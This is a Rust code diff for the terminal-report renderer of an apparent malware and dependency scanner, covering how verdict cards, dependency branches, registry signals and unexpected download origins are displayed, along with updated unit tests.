@@ -19,7 +19,7 @@ use super::{
 use crate::fetch::DependencyRegistry;
 use crate::interpret::Interpretation;
 use crate::model::{Classification, Decision, Level};
-use crate::output::{self, BloomMark, Ink, TerminalTrait};
+use crate::output::{self, BloomMark, DependencyStatus, Ink, TerminalTrait};
 
 /// Write the `--format tiny` view (machine/LLM-facing, never colored): one
 /// ML-verdict line — the gate, the model probability, matched false-positive
@@ -126,6 +126,10 @@ pub(super) struct CardProvenance {
 /// What a terminal card says about the artifact besides its findings.
 pub(super) struct CardHead<'a> {
     pub(super) decision: &'a Decision,
+    /// The artifact's own reading, before any member or dependency raised it.
+    pub(super) own: Classification,
+    /// What raised `decision` above `own`, for the banner; see [`raised_by`].
+    pub(super) raised_by: Option<String>,
     pub(super) reasons: &'a [Reason],
     pub(super) interpretation: Option<&'a Interpretation>,
     /// Uplink's reason, when no LLM interpretation was asked for.
@@ -195,25 +199,27 @@ fn terminal_finding_path(path: &str) -> String {
 
 fn terminal_note_line(file: &FileAnalysis, finding_id: &str) -> Option<u64> {
     let notes = cleave::context::notes(&file.findings, &file.context);
-    for (line, notes) in file.context.iter().zip(notes) {
-        let Some(note) = notes.iter().find(|n| n.id.as_str() == finding_id) else {
-            continue;
-        };
-        if let Some(base_line) = line.line {
-            let relative = note.off.saturating_sub(line.loc);
-            let upto = usize::try_from(relative)
-                .unwrap_or(usize::MAX)
-                .min(line.data.len());
-            let added = line.data[..upto].iter().filter(|&&b| b == b'\n').count();
-            let added = u64::try_from(added).unwrap_or(u64::MAX);
-            return Some(base_line.saturating_add(added));
-        }
-        // Byte offsets are precise but add little triage value in the compact
-        // trait grid. Keep source lines when available; otherwise the filename
-        // is the useful anchor.
-        return None;
-    }
-    None
+    let note = notes
+        .iter()
+        .flatten()
+        .find(|n| n.id.as_str() == finding_id)?;
+    context_line_at(file, note.off)
+}
+
+/// The source line holding byte `offset` of `file`, when one of its context
+/// windows covers that byte and knows its line. Byte offsets are precise but
+/// add little triage value in the compact trait grid; without a line, the
+/// file name is the useful anchor.
+fn context_line_at(file: &FileAnalysis, offset: u64) -> Option<u64> {
+    let window = file.context.iter().find(|w| {
+        offset
+            .checked_sub(w.loc)
+            .is_some_and(|rel| usize::try_from(rel).is_ok_and(|rel| rel < w.data.len()))
+    })?;
+    let base = window.line?;
+    let upto = usize::try_from(offset - window.loc).unwrap_or(usize::MAX);
+    let added = window.data[..upto].iter().filter(|&&b| b == b'\n').count();
+    Some(base.saturating_add(u64::try_from(added).unwrap_or(u64::MAX)))
 }
 
 /// Where a finding sits, for its card row: a line in the primary file, or a
@@ -247,6 +253,23 @@ fn terminal_finding_location(
     location
 }
 
+/// Whether a finding points at a place in the bytes — a matched span, or a
+/// composite leg at a line or offset — rather than describing the file as a
+/// whole: a member count, an entropy figure, a name. A notable whole-file
+/// property is a fact about the artifact, not evidence of what it does, so
+/// the card leaves it to the JSON; the same rule keeps the LLM view to
+/// annotations beside code.
+fn finding_is_anchored(file: &FileAnalysis, finding: &Finding) -> bool {
+    file.composite_sources
+        .get(finding.id.as_str())
+        .is_some_and(|sources| {
+            sources
+                .iter()
+                .any(|s| s.line.is_some() || s.offset.is_some())
+        })
+        || !cleave::types::finding_spans(finding).is_empty()
+}
+
 /// Whether a finding belongs to the file that lists it.
 ///
 /// `src` alone is not the test. It marks an *inherited copy* — the finding was
@@ -264,8 +287,10 @@ fn finding_is_native(file: &FileAnalysis, finding: &Finding) -> bool {
 
 /// The (at most three) findings a card shows for `files`, the first of which is
 /// the card's primary file: strongest severity first, shallower layers before
-/// deeper ones, one per behavioral family before a second from any.
-fn terminal_top_traits(files: &[&FileAnalysis]) -> Vec<TerminalTrait> {
+/// deeper ones, one per behavioral family before a second from any. Nothing
+/// weaker than `floor` is listed (see [`row_floor`]), and a notable finding
+/// must be anchored ([`finding_is_anchored`]).
+fn terminal_top_traits(files: &[&FileAnalysis], floor: Criticality) -> Vec<TerminalTrait> {
     let by_id: HashMap<u32, &FileAnalysis> = files.iter().map(|f| (f.id, *f)).collect();
     let primary_id = files.first().map(|f| f.id);
     let mut deepest: HashMap<&str, u32> = HashMap::new();
@@ -284,10 +309,11 @@ fn terminal_top_traits(files: &[&FileAnalysis]) -> Vec<TerminalTrait> {
             let deepest = &deepest;
             file.findings.iter().filter_map(move |finding| {
                 (finding_is_native(file, finding)
-                    && finding.crit >= Criticality::Notable
+                    && finding.crit >= floor
                     && deepest
                         .get(finding.id.as_str())
-                        .is_none_or(|depth| *depth == file.depth))
+                        .is_none_or(|depth| *depth == file.depth)
+                    && (finding.crit > Criticality::Notable || finding_is_anchored(file, finding)))
                 .then_some((file, finding))
             })
         })
@@ -369,12 +395,14 @@ fn card_head(files: &[&FileAnalysis], head: &CardHead<'_>, is_container: bool) -
     // banner or the previous card) and ends flush — the footer brings its own
     // spacing — so a clean scan's quiet summary still hugs the banner.
     let mut out = String::from("\n");
-    if output::color_enabled() {
+    let color = output::color_enabled();
+    if color {
         out.push_str(&output::terminal_rule(
             decision.class,
             decision.probability,
             decision.threshold,
             decision.level,
+            head.raised_by.as_deref(),
             terminal_width(),
         ));
         out.push('\n');
@@ -394,6 +422,10 @@ fn card_head(files: &[&FileAnalysis], head: &CardHead<'_>, is_container: bool) -
         size,
         is_container,
     ));
+    // Plain output has no rule to carry the note; it closes the artifact line.
+    if !color && let Some(note) = &head.raised_by {
+        let _ = write!(out, " \u{00b7} {}", output::tty_text(note));
+    }
     out.push('\n');
     let rows = [
         root.and_then(|root| terminal_identity_summary(root, head.label))
@@ -432,18 +464,28 @@ pub(super) fn render_terminal_context(
     }
 
     let mut out = card_head(files, head, is_container);
-    if let Some(interp) = output::terminal_interpretation(head.interpretation)
-        .or_else(|| head.uplink_reason.map(output::terminal_uplink_reason))
+    let explained = if let Some(interp) =
+        output::terminal_interpretation(head.interpretation, head.decision.class)
+            .or_else(|| head.uplink_reason.map(output::terminal_uplink_reason))
     {
         out.push_str(&interp);
         out.push('\n');
+        true
     } else if let Some(trailer) = output::terminal_trailer(head.reasons) {
         // Without an LLM, keep the model's compact explanation in the same slot.
         out.push_str(&trailer);
         out.push('\n');
-    }
+        true
+    } else {
+        head.raised_by.is_some()
+    };
 
-    let body = output::terminal_trait_rows(&terminal_top_traits(files), terminal_width());
+    let traits = terminal_top_traits(files, row_floor(head.decision.class));
+    if !explained && let Some(reason) = model_only_reason(head.decision.class, &traits) {
+        out.push_str(&output::reason_line(reason));
+        out.push('\n');
+    }
+    let body = output::terminal_trait_rows(&traits, terminal_width());
     if !body.trim().is_empty() {
         out.push_str(&body);
     }
@@ -452,6 +494,91 @@ pub(super) fn render_terminal_context(
         out.pop();
     }
     out
+}
+
+/// The weakest finding a card for `verdict` lists. A suspicious or hostile
+/// verdict may fill its rows with notable findings, hints at what the model
+/// weighed; on a benign card they are unremarkable by definition, so only the
+/// static findings that disagree with the verdict show.
+fn row_floor(verdict: Classification) -> Criticality {
+    if verdict >= Classification::Suspicious {
+        Criticality::Notable
+    } else {
+        Criticality::Suspicious
+    }
+}
+
+/// The reason row for a suspicious or hostile verdict that no shown finding
+/// reaches — one the model reached without a rule at that severity — so the
+/// badge is never left standing over rows too weak to justify it.
+fn model_only_reason(verdict: Classification, traits: &[TerminalTrait]) -> Option<&'static str> {
+    let needed = match verdict {
+        Classification::Hostile => Criticality::Hostile,
+        Classification::Suspicious => Criticality::Suspicious,
+        Classification::Benign => return None,
+    };
+    (!traits.iter().any(|t| t.criticality >= needed)).then_some("model verdict alone")
+}
+
+/// What raised a card's verdict above the artifact's own reading, for its
+/// banner: `via <member>` when one of the artifact's own files did, `via N
+/// files` when several did, and the dependency (or `N dependencies`) when only
+/// fetched content reached the verdict. `None` when the artifact's own reading
+/// is the verdict, or when the LLM raised it — its line says why.
+pub(super) fn raised_by(
+    head: &CardHead<'_>,
+    members: &MemberEvals,
+    fetched: Fetched<'_>,
+    index: &ReportIndex<'_>,
+) -> Option<String> {
+    let verdict = head.decision.class;
+    if head.own >= verdict {
+        return None;
+    }
+    let sidecars: HashSet<u64> = fetched
+        .registries
+        .iter()
+        .map(|r| u64::from(r.file_id))
+        .collect();
+    let mut external = false;
+    let mut own = Vec::new();
+    for (&id, member) in members.iter().filter(|(_, m)| m.classification >= verdict) {
+        let fetched = u32::try_from(id).is_ok_and(|id| index.is_fetched(id));
+        if fetched || sidecars.contains(&id) {
+            external = true;
+        } else {
+            own.push(member);
+        }
+    }
+    match own.as_slice() {
+        [member] => return Some(format!("via {}", member_display_path(&member.path))),
+        [] => {}
+        many => return Some(format!("via {} files", many.len())),
+    }
+    if !external {
+        return None;
+    }
+    let deps: Vec<String> = fetched_subjects(fetched, index)
+        .iter()
+        .filter(|s| s.verdict().is_some_and(|v| v.class >= verdict))
+        .map(|s| display_locator(&s.edge.locator))
+        .chain(
+            fetched
+                .registries
+                .iter()
+                .filter(|r| {
+                    members
+                        .get(&u64::from(r.file_id))
+                        .is_some_and(|m| m.classification >= verdict)
+                })
+                .map(|r| display_locator(&r.locator)),
+        )
+        .collect();
+    Some(match deps.as_slice() {
+        [one] => format!("via {one}"),
+        [] => "via dependencies".to_string(),
+        many => format!("via {} dependencies", many.len()),
+    })
 }
 
 /// The id of the depth-1 ancestor of `file` — the top-level package it belongs
@@ -493,7 +620,10 @@ fn member_grid(
     let mut traits = Vec::new();
     for pkg in notable.iter().take(3) {
         let file = *by_id.get(&pkg.id)?;
-        if let Some(mut finding) = terminal_top_traits(&[file]).into_iter().next() {
+        if let Some(mut finding) = terminal_top_traits(&[file], row_floor(pkg.decision.class))
+            .into_iter()
+            .next()
+        {
             let path = terminal_safe_text(&package_display_path(&file.path));
             finding.location = finding
                 .location
@@ -555,7 +685,7 @@ fn render_archive_cards(
 
     // ── Banner: verdict rule → 📦 name · TYPE · size → hash ──
     let mut out = card_head(files, head, true);
-    if let Some(interp) = output::terminal_interpretation(head.interpretation)
+    if let Some(interp) = output::terminal_interpretation(head.interpretation, head.decision.class)
         .or_else(|| head.uplink_reason.map(output::terminal_uplink_reason))
     {
         out.push_str(&interp);
@@ -621,7 +751,7 @@ fn render_archive_cards(
             .filter_map(|id| by_id.get(id).copied())
             .collect();
         let rows = output::terminal_trait_rows(
-            &terminal_top_traits(&package),
+            &terminal_top_traits(&package, row_floor(pkg.decision.class)),
             terminal_width().saturating_sub(2),
         );
         if embedded_tree {
@@ -749,7 +879,7 @@ fn archive_own_rows(files: &[&FileAnalysis], root: &FileAnalysis) -> Option<Stri
         .map(|&f| if f.id == root.id { &own_root } else { f })
         .collect();
     let rows = output::terminal_trait_rows(
-        &terminal_top_traits(&view),
+        &terminal_top_traits(&view, Criticality::Notable),
         terminal_width().saturating_sub(2),
     );
     (!rows.trim().is_empty()).then_some(rows)
@@ -822,60 +952,45 @@ fn package_display_path(path: &str) -> String {
     )
 }
 
-/// Human-facing counterpart to the LLM render: the same fetched subjects, with
-/// provenance before traits, for suspicious or hostile subjects. Only processed
-/// acquisition and registry fields are included.
+/// One dependency's branch in a card's tree.
+struct DependencyBranch {
+    status: DependencyStatus,
+    locator: String,
+    location: String,
+    body: String,
+}
+
+/// The human-facing account of what a scan fetched: a branch for each
+/// dependency worth a look — graded suspicious or hostile, or carrying a
+/// suspicious finding however it graded — and for each package whose registry
+/// record flags it (pulled, or held for security) though no bytes landed,
+/// worst first under one `Dependencies` heading. Each branch is a single line
+/// — verdict, locator, where it was declared — over the few rows that explain
+/// it, provenance before findings. `None` when no dependency qualifies.
+///
+/// Nothing is footnoted for the dependencies that stayed quiet. Their count
+/// says nothing at the decision point — the streamed fetch summary already
+/// reports how many were retrieved — and a section that ends by naming what it
+/// declined to show reads as withheld evidence rather than a clean pass.
 pub(super) fn render_terminal_fetch_context(
     fetched: Fetched<'_>,
     report: &cleave::AnalysisReport,
     index: &ReportIndex<'_>,
 ) -> Option<String> {
-    struct FetchBranch {
-        verdict: Option<(Classification, f32)>,
-        subject: &'static str,
-        source: String,
-        body: String,
-    }
-    let mut out = String::new();
+    let width = terminal_width().min(output::MAX_ROW_WIDTH);
+    let rows_width = width.saturating_sub(output::BRANCH_STEM_WIDTH);
     let mut branches = Vec::new();
 
     for subject in fetched_subjects(fetched, index) {
         // A severe static finding remains an issue even when the model grades
         // these bytes benign. Merely notable dependencies stay out of this view.
-        let severe_finding = subject.has_finding(index, Criticality::Suspicious);
-        let adverse_verdict = subject
-            .verdict()
-            .is_some_and(|verdict| verdict.class >= Classification::Suspicious);
-        if !severe_finding && !adverse_verdict {
+        let verdict = subject.verdict();
+        if !subject.has_finding(index, Criticality::Suspicious)
+            && !verdict.is_some_and(|v| v.class >= Classification::Suspicious)
+        {
             continue;
         }
         let rec = subject.edge;
-        let mut body = String::new();
-        let _ = writeln!(
-            body,
-            "{}",
-            output::terminal_reference_locator_row(&rec.locator)
-        );
-        write_terminal_fetch_redirects(&mut body, rec);
-        let _ = writeln!(
-            body,
-            "{}",
-            output::terminal_reference_hash_row(
-                &subject.root.sha256,
-                &subject.root.file_type,
-                subject.root.size,
-            )
-        );
-        let mut signals = Vec::new();
-        if matches!(rec.outcome, fletch::fetch::Outcome::PinMismatch) {
-            signals.push("checksum mismatch");
-        }
-        if let Some(registry) = subject.registry {
-            write_terminal_registry_provenance(&mut body, registry, &mut signals, true);
-        } else if !signals.is_empty() {
-            let _ = writeln!(body, " \u{00b7}   signals  {}", signals.join(" · "));
-        }
-
         let view: Vec<&FileAnalysis> = report
             .files
             .iter()
@@ -884,128 +999,190 @@ pub(super) fn render_terminal_fetch_context(
                     || subject.registry.is_some_and(|r| r.file_id == file.id)
             })
             .collect();
-        let rows = output::terminal_trait_rows(
-            &terminal_top_traits(&view),
-            terminal_width().saturating_sub(3),
-        );
-        for row in rows.lines() {
-            let _ = writeln!(body, "{row}");
+        let floor = verdict.map_or(Criticality::Suspicious, |v| row_floor(v.class));
+        let traits = terminal_top_traits(&view, floor);
+        let mut body = String::new();
+        if let Some(verdict) = verdict
+            && let Some(alone) = model_only_reason(verdict.class, &traits)
+        {
+            let reason = subject.deciding_member().map_or_else(
+                || alone.to_string(),
+                |member| format!("model flags {}", member_display_path(&member.path)),
+            );
+            push_reason(&mut body, &reason, rows_width);
         }
-        branches.push(FetchBranch {
-            verdict: subject.verdict().map(|v| (v.class, v.probability)),
-            subject: if rec.kind == fletch::RefKind::Dependency {
-                "dependency"
-            } else {
-                "external URL"
-            },
-            source: terminal_fetch_source(rec, index),
+        if let Some(origin) = unusual_origin(rec) {
+            push_reason(&mut body, &origin, rows_width);
+        }
+        let mut signals = Vec::new();
+        if matches!(rec.outcome, fletch::fetch::Outcome::PinMismatch) {
+            signals.push("checksum mismatch");
+        }
+        match subject.registry {
+            Some(registry) => push_registry_rows(&mut body, registry, signals, false, rows_width),
+            None if !signals.is_empty() => push_reason(&mut body, &signals.join(" · "), rows_width),
+            None => {}
+        }
+        push_rows(&mut body, &traits, rows_width);
+        branches.push(DependencyBranch {
+            status: verdict.map_or(DependencyStatus::Ungraded, DependencyStatus::Graded),
+            locator: display_locator(&rec.locator),
+            location: declared_at(rec, index),
             body,
         });
     }
 
-    for (index, branch) in branches.iter().enumerate() {
-        if index == 0 {
-            out.push('\n');
-        }
-        out.push_str(&output::terminal_reference_branch(
-            branch.verdict,
-            branch.subject,
-            &branch.source,
-            &branch.body,
-            index + 1 == branches.len(),
-        ));
-    }
-
     for registry in registry_only(fetched) {
         // A registry-only entry (no bytes fetched, so no verdict) is shown only
-        // when the registry itself flags it hostile — a pulled version or a
-        // security hold. "Older than fetch age limit" and other benign states are
-        // not findings, and showing them would bury the ones that are.
+        // when the registry itself flags it — a pulled version or a security
+        // hold. "Older than fetch age limit" and other benign states are not
+        // findings, and showing them would bury the ones that are.
         let record = &registry.provenance.record;
-        if record.version_removed != Some(true) && record.security_hold != Some(true) {
+        let status = if record.security_hold == Some(true) {
+            "ON HOLD"
+        } else if record.version_removed == Some(true) {
+            "REMOVED"
+        } else {
             continue;
-        }
-        let status = registry
-            .artifact_skip
-            .unwrap_or("REGISTRY ONLY")
-            .to_uppercase();
-        let _ = writeln!(
-            out,
-            "\n{}",
-            output::terminal_reference_status_heading(&status, "REGISTRY")
-        );
-        let _ = writeln!(
-            out,
-            "{}",
-            output::terminal_reference_locator(&registry.locator)
-        );
-        let mut signals = Vec::new();
-        write_terminal_registry_provenance(&mut out, registry, &mut signals, false);
+        };
         let view: Vec<&FileAnalysis> = report
             .files
             .iter()
             .filter(|file| file.id == registry.file_id)
             .collect();
-        let rows = output::terminal_trait_rows(
-            &terminal_top_traits(&view),
-            terminal_width().saturating_sub(3),
+        let mut body = String::new();
+        push_registry_rows(&mut body, registry, Vec::new(), true, rows_width);
+        push_rows(
+            &mut body,
+            &terminal_top_traits(&view, Criticality::Notable),
+            rows_width,
         );
-        for row in rows.lines() {
-            let _ = writeln!(out, "   {row}");
-        }
+        branches.push(DependencyBranch {
+            status: DependencyStatus::Registry(status),
+            locator: display_locator(&registry.locator),
+            location: String::new(),
+            body,
+        });
     }
 
-    // Nothing is footnoted for the artifacts that stayed quiet. Their count
-    // says nothing at the decision point — the streamed fetch summary already
-    // reports how many were retrieved — and a section that ends by naming what
-    // it declined to show reads as withheld evidence rather than a clean pass.
-    (!out.is_empty()).then_some(out)
+    if branches.is_empty() {
+        return None;
+    }
+    // Stable: fetch order holds among equals.
+    branches.sort_by(|a, b| branch_order(a.status, b.status));
+    let mut out = format!("\n{}\n", output::terminal_dependency_heading());
+    let last = branches.len() - 1;
+    for (i, branch) in branches.iter().enumerate() {
+        out.push_str(&output::terminal_dependency_branch(
+            branch.status,
+            &branch.locator,
+            &branch.location,
+            &branch.body,
+            i == last,
+            width,
+        ));
+    }
+    Some(out)
 }
 
-fn terminal_fetch_source(rec: &FetchRecord, index: &ReportIndex<'_>) -> String {
-    rec.source_sha256
+/// Graded branches worst first, then those the model could not grade, then
+/// registry-only records.
+fn branch_order(a: DependencyStatus, b: DependencyStatus) -> std::cmp::Ordering {
+    use DependencyStatus::{Graded, Registry, Ungraded};
+    use std::cmp::Ordering::{Equal, Greater, Less};
+    match (a, b) {
+        (Graded(a), Graded(b)) => worst_first(&a, &b),
+        (Graded(_), _) | (Ungraded, Registry(_)) => Less,
+        (_, Graded(_)) | (Registry(_), Ungraded) => Greater,
+        (Ungraded, Ungraded) | (Registry(_), Registry(_)) => Equal,
+    }
+}
+
+/// A dependency's locator as a reader needs it: a PURL without the qualifiers
+/// that only pick which file of the release was fetched (`checksum`,
+/// `file_name` — the bytes' own hash pins those), keeping any that could swap
+/// the release itself (`repository_url`, `download_url`). Anything else — a
+/// URL — as it was written.
+fn display_locator(locator: &str) -> String {
+    fletch::purl::Purl::parse(locator)
+        .map_or_else(|_| locator.to_owned(), |purl| purl.identity().to_string())
+}
+
+/// A member of a fetched payload or archive, by its path inside it.
+fn member_display_path(path: &str) -> String {
+    decoded_region_display_path(path).unwrap_or_else(|| {
+        terminal_safe_text(&collapse_decoded_dup(path).replace(ARCHIVE_DELIMITER, "/"))
+    })
+}
+
+/// Where a dependency was declared, for its branch's location column: the
+/// declaring file and, when a context window holds the reference, its line —
+/// `Dockerfile:14`, or `line 14` in the scanned file itself.
+fn declared_at(rec: &FetchRecord, index: &ReportIndex<'_>) -> String {
+    let Some(file) = rec
+        .source_sha256
         .as_deref()
         .and_then(|sha| index.by_sha.get(sha))
-        .map_or_else(
-            || "<unknown>".to_string(),
-            |file| {
-                if file.depth == 0 {
-                    "this file".to_string()
-                } else {
-                    terminal_finding_path(&file.path)
-                }
-            },
-        )
+    else {
+        return String::new();
+    };
+    let line = rec
+        .source_offset
+        .and_then(|offset| context_line_at(file, offset));
+    if file.depth == 0 {
+        return line.map_or_else(String::new, |line| format!("line {line}"));
+    }
+    let path = terminal_finding_path(&file.path);
+    line.map_or_else(|| path.clone(), |line| format!("{path}:{line}"))
 }
 
-fn write_terminal_fetch_redirects(out: &mut String, rec: &FetchRecord) {
+/// Where a dependency's bytes were served from, when that is news: a resolved
+/// URL, or the end of its redirects, that is not a recognized download from
+/// the locator's own registry. A PyPI package served by files.pythonhosted.org
+/// tells the reader nothing; one served from anywhere else is the first thing
+/// to check.
+fn unusual_origin(rec: &FetchRecord) -> Option<String> {
+    let typ = fletch::purl::Purl::parse(&rec.locator)
+        .ok()
+        .map(|purl| purl.typ().to_owned());
+    let expected = |url: &str| {
+        url == rec.locator
+            || typ.as_deref().is_some_and(|typ| {
+                fletch::purl::Purl::from_url(url).is_some_and(|purl| purl.typ() == typ)
+            })
+    };
     let resolved = rec.resolved_url.as_deref();
-    if let Some(resolved) = resolved.filter(|url| *url != rec.locator) {
-        let _ = writeln!(out, " \u{00b7}   resolved  {}", output::tty_text(resolved));
-    }
-    if let Some(final_url) = rec
+    let final_url = rec
         .final_url
         .as_deref()
-        .filter(|url| Some(*url) != resolved && *url != rec.locator)
-    {
-        let _ = writeln!(out, " \u{00b7}   final  {}", output::tty_text(final_url));
-    }
+        .filter(|url| Some(*url) != resolved);
+    // The last hop served the bytes, so it is the one to name.
+    [final_url, resolved]
+        .into_iter()
+        .flatten()
+        .find(|url| !expected(url))
+        .map(|url| format!("served from {}", output::tty_text(url)))
 }
 
-fn write_terminal_registry_provenance(
+/// The registry's account of a dependency as at most two reason rows: its
+/// standing (age, downloads, maintainers) and any warning signals on one,
+/// a deprecation notice on the other. `flags_in_status` drops the removal and
+/// security-hold signals a registry-only branch already names in its verdict
+/// slot. The registry and metadata URLs behind the record stay in the JSON.
+fn push_registry_rows(
     out: &mut String,
     registry: &DependencyRegistry,
-    signals: &mut Vec<&'static str>,
-    marker_rows: bool,
+    mut signals: Vec<&'static str>,
+    flags_in_status: bool,
+    width: usize,
 ) {
     let record = &registry.provenance.record;
-    let prefix = if marker_rows { " \u{00b7}   " } else { "    " };
-    let mut summary = Vec::new();
+    let mut parts = Vec::new();
     if let Some(age) = record.age_days {
-        summary.push(format!("{age}d old"));
+        parts.push(format!("{age}d old"));
     }
     if let Some(downloads) = record.downloads_recent.or(record.downloads_total) {
-        summary.push(format!("{downloads} downloads"));
+        parts.push(format!("{} downloads", output::with_commas(downloads)));
     }
     if let Some(maintainers) = record.maintainers {
         let noun = if maintainers == 1 {
@@ -1013,16 +1190,15 @@ fn write_terminal_registry_provenance(
         } else {
             "maintainers"
         };
-        summary.push(format!("{maintainers} {noun}"));
+        parts.push(format!("{maintainers} {noun}"));
     }
-    if !summary.is_empty() {
-        let _ = writeln!(out, "{prefix}registry  {}", summary.join(" · "));
-    }
-    if record.version_removed == Some(true) {
-        signals.push("version removed");
-    }
-    if record.security_hold == Some(true) {
-        signals.push("security hold");
+    if !flags_in_status {
+        if record.version_removed == Some(true) {
+            signals.push("version removed");
+        }
+        if record.security_hold == Some(true) {
+            signals.push("security hold");
+        }
     }
     if record.publisher_in_maintainers == Some(false) {
         signals.push("publisher not in maintainers");
@@ -1033,19 +1209,32 @@ fn write_terminal_registry_provenance(
     if record.has_install_script == Some(true) {
         signals.push("install script");
     }
+    parts.extend(signals.into_iter().map(str::to_owned));
+    if !parts.is_empty() {
+        push_reason(out, &parts.join(" \u{00b7} "), width);
+    }
     if let Some(deprecated) = record.deprecated.as_deref() {
-        // Publisher-written text, like the repository URL below: escaped so
-        // a deprecation notice cannot drive the terminal.
-        let _ = writeln!(out, "{prefix}deprecated  {}", output::tty_text(deprecated));
+        // Publisher-written text: escaped so a notice cannot drive the terminal.
+        push_reason(
+            out,
+            &format!("deprecated: {}", output::tty_text(deprecated)),
+            width,
+        );
     }
-    if !signals.is_empty() {
-        let _ = writeln!(out, "{prefix}signals  {}", signals.join(" · "));
-    }
-    if let Some(repository) = record.repository.as_deref() {
-        let _ = writeln!(out, "{prefix}upstream  {}", output::tty_text(repository));
-    }
-    for url in registry.provenance.source_urls() {
-        let _ = writeln!(out, "{prefix}metadata  {}", output::tty_text(&url));
+}
+
+/// Append one reason row (` ·   text`) fitted to `width` columns.
+fn push_reason(out: &mut String, text: &str, width: usize) {
+    /// Leading space + marker rail + gutter.
+    const PREFIX_WIDTH: usize = 5;
+    let text = output::elide(text, width.saturating_sub(PREFIX_WIDTH), output::Keep::Head);
+    let _ = writeln!(out, "{}", output::reason_line(&text));
+}
+
+/// Append a branch's finding rows, fitted to `width` columns.
+fn push_rows(out: &mut String, traits: &[TerminalTrait], width: usize) {
+    for row in output::terminal_trait_rows(traits, width).lines() {
+        let _ = writeln!(out, "{row}");
     }
 }
 
@@ -1085,7 +1274,10 @@ mod tests {
             ]
         }));
 
-        let traits = terminal_top_traits(&report.files.iter().collect::<Vec<_>>());
+        let traits = terminal_top_traits(
+            &report.files.iter().collect::<Vec<_>>(),
+            Criticality::Notable,
+        );
         assert_eq!(traits.len(), 1);
         assert_eq!(traits[0].description, "Archive dropper");
         assert_eq!(traits[0].location, "agent.py:42");
@@ -1103,16 +1295,33 @@ mod tests {
                     {"id": "capabilities/network::one", "desc": "Contacts remote host", "conf": 0.99, "crit": "suspicious"},
                     {"id": "evasion/packing::one", "desc": "Packed executable", "conf": 0.98, "crit": "suspicious"},
                     {"id": "metadata/identity::one", "desc": "Unsigned identity", "conf": 0.97, "crit": "notable"},
-                    {"id": "metadata/toolchain::one", "desc": "Compiler metadata", "conf": 0.96, "crit": "notable"}
+                    {"id": "metadata/toolchain::one", "desc": "Compiler metadata", "conf": 0.96, "crit": "notable"},
+                    {"id": "micro-behaviors/process/env::one", "desc": "Reads environment variables", "conf": 0.9, "crit": "notable",
+                     "evidence": [{"method": "string", "source": "raw", "value": "getenv", "offsets": [64]}]}
                 ]
             }]
         }));
 
-        let traits = terminal_top_traits(&report.files.iter().collect::<Vec<_>>());
+        // The anchored notable fills the third row; the whole-file identity
+        // facts, more confident but pointing at no place, do not.
+        let traits = terminal_top_traits(
+            &report.files.iter().collect::<Vec<_>>(),
+            Criticality::Notable,
+        );
         assert_eq!(traits.len(), 3);
         assert_eq!(traits[0].description, "Contacts remote host");
         assert_eq!(traits[1].description, "Packed executable");
-        assert_eq!(traits[2].description, "Unsigned identity");
+        assert_eq!(traits[2].description, "Reads environment variables");
+
+        // A benign card lists only the findings that disagree with it.
+        let files: Vec<_> = report.files.iter().collect();
+        let benign = terminal_top_traits(&files, row_floor(Classification::Benign));
+        assert_eq!(benign.len(), 2);
+        assert!(
+            benign
+                .iter()
+                .all(|t| t.criticality >= Criticality::Suspicious)
+        );
     }
 
     #[test]
@@ -1137,7 +1346,10 @@ mod tests {
             ]
         }));
 
-        let traits = terminal_top_traits(&report.files.iter().collect::<Vec<_>>());
+        let traits = terminal_top_traits(
+            &report.files.iter().collect::<Vec<_>>(),
+            Criticality::Notable,
+        );
         assert_eq!(traits.len(), 1);
         assert_eq!(traits[0].location, "payload.exe");
         assert!(!traits[0].location.contains("@0x"));
@@ -1254,43 +1466,167 @@ mod tests {
         serde_json::from_value(serde_json::json!({"version": "3"})).unwrap()
     }
 
-    #[test]
-    fn terminal_url_fetch_omits_duplicate_urls_and_never_shortens_sha256() {
-        let sha = "a".repeat(64);
-        let mut rec: fletch::fetch::FetchRecord = serde_json::from_value(serde_json::json!({
+    fn fetch_record(locator: &str, resolved: &str) -> FetchRecord {
+        serde_json::from_value(serde_json::json!({
             "source_sha256": "r".repeat(64),
             "source_offset": 42,
             "kind": "url_fetch",
-            "locator": "https://example.test/stage.sh",
-            "resolved_url": "https://example.test/stage.sh",
-            "final_url": "https://example.test/stage.sh",
-            "content_sha256": sha,
+            "locator": locator,
+            "resolved_url": resolved,
+            "content_sha256": "a".repeat(64),
             "fetched_at": 1,
             "served": "network",
             "outcome": "ok",
         }))
-        .unwrap();
+        .unwrap()
+    }
+
+    /// A URL is named only when it is news: never when it repeats the
+    /// locator or is the locator's own registry serving it, always when the
+    /// bytes came from somewhere else.
+    #[test]
+    fn terminal_origin_names_only_an_unexpected_source() {
+        let mut rec = fetch_record(
+            "https://example.test/stage.sh",
+            "https://example.test/stage.sh",
+        );
+        rec.final_url = Some("https://example.test/stage.sh".to_string());
+        assert_eq!(unusual_origin(&rec), None);
+        rec.final_url = Some("https://cdn.example.test/stage.sh".to_string());
+        assert_eq!(
+            unusual_origin(&rec).as_deref(),
+            Some("served from https://cdn.example.test/stage.sh")
+        );
+
+        let pypi = "https://files.pythonhosted.org/packages/d8/94/e6c3/ty-0.0.112.tar.gz";
+        let rec = fetch_record("pkg:pypi/ty@0.0.112?file_name=ty-0.0.112.tar.gz", pypi);
+        assert_eq!(unusual_origin(&rec), None);
+        let rec = fetch_record(
+            "pkg:pypi/ty@0.0.112",
+            "https://mirror.example/ty-0.0.112.tar.gz",
+        );
+        assert_eq!(
+            unusual_origin(&rec).as_deref(),
+            Some("served from https://mirror.example/ty-0.0.112.tar.gz")
+        );
+        // A registry's download for another ecosystem is not this one's.
+        let rec = fetch_record("pkg:npm/ty@0.0.112", pypi);
+        assert!(unusual_origin(&rec).is_some());
+    }
+
+    /// The qualifiers that only pick a file of the release go; the ones that
+    /// could swap the release itself stay; a URL is left as written.
+    #[test]
+    fn terminal_locator_keeps_only_release_changing_qualifiers() {
+        assert_eq!(
+            display_locator(
+                "pkg:pypi/ty@0.0.112?checksum=sha256:8e7e,md5:7503&file_name=ty-0.0.112.tar.gz"
+            ),
+            "pkg:pypi/ty@0.0.112"
+        );
+        assert!(
+            display_locator("pkg:pypi/ty@0.0.112?repository_url=https://mirror.example/simple")
+                .contains("repository_url=")
+        );
+        assert_eq!(
+            display_locator("https://example.test/stage.sh"),
+            "https://example.test/stage.sh"
+        );
+    }
+
+    /// Where a dependency was declared: the line in the scanned file itself,
+    /// or the declaring member with its line — and only the name when no
+    /// context window holds the reference.
+    #[test]
+    fn terminal_dependency_location_names_the_declaring_line() {
         let mut report = empty_report();
